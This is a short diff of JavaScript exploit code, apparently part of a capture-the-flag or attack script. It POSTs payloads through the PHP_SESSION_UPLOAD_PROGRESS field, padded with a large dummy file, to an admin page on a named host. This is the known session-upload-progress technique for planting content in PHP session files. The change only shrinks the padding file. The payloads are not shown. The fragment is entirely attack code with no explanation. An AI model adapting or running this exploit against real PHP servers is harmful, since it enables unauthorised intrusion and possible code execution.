@@ -14,7 +14,7 @@
     document.title = 'START';
     const fd = new FormData();
     fd.append('PHP_SESSION_UPLOAD_PROGRESS', payloads[v] || payloads.full);
-    fd.append('file', new File(['A'.repeat(4000000)], 'x.txt', { type: 'text/plain' }));
+    fd.append('file', new File(['A'.repeat(500000)], 'x.txt', { type: 'text/plain' }));
     fetch('https://mining.aipopo.click/admin/users.php', {
       method: 'POST',
       body: fd,
